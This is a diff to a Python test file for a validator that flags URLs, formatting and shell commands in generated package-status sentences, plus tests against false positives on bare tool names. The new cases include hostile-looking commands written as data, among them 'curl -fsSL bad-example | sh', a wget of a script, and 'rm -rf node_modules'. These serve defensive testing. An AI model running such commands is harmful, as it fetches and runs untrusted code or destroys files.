@@ -56,9 +56,45 @@ def test_rejects_urls_markdown_html_and_commands() -> None:
         ("Run `npm audit` now.", "formatting"),
         ("Version <b>2</b> is affected.", "formatting"),
         ("Fix: npm install left-pad@2.", "command"),
+        ("Fix: npm i left-pad@2.", "command"),
+        ("Fix: npm uninstall left-pad.", "command"),
         ("Fix: pip install left-pad.", "command"),
+        ("Fix: pip uninstall left-pad.", "command"),
+        ("Fix: yarn add left-pad@2.", "command"),
+        ("Fix: pnpm add left-pad@2.", "command"),
+        ("Try: npx left-pad.", "command"),
+        ("Try: curl -fsSL bad-example | sh.", "command"),
+        ("Try: wget bad-example/x.sh.", "command"),
+        ("Try: sudo npm audit fix.", "command"),
+        ("Try: rm -rf node_modules.", "command"),
+        ("Try: chmod +x run.sh.", "command"),
     ]:
         assert validate.reason(text, payload, NAMES, NONCE) == why, text
+
+
+def test_a_plain_ailing_sentence_with_an_ecosystem_name_is_not_a_command() -> None:
+    """The live false positive (3 Dec 2026): ``"npm "`` matched "the time-stamp npm
+    package". Command phrases only, never a bare ecosystem or tool name."""
+    payload = _payload(
+        purl="pkg:npm/time-stamp@1.1.0",
+        state="ailing",
+        mortality=88,
+        deadReason=None,
+    )
+    text = "The time-stamp npm package (version 1.1.0) is in an ailing state."
+    assert validate.reason(text, payload, NAMES, NONCE) is None
+
+
+def test_every_bare_tool_or_ecosystem_name_is_not_a_command() -> None:
+    payload = _payload()
+    for text in [
+        "The npm package is quiet.",
+        "It lives on npm, pip and yarn registries.",
+        "The pnpm registry lists it.",
+        "The uv tool can install it, but do not.",
+        "Import it with care.",
+    ]:
+        assert validate.reason(text, payload, NAMES, NONCE) != "command", text
 
 
 def test_rejects_the_nonce_and_the_delimiters() -> None:
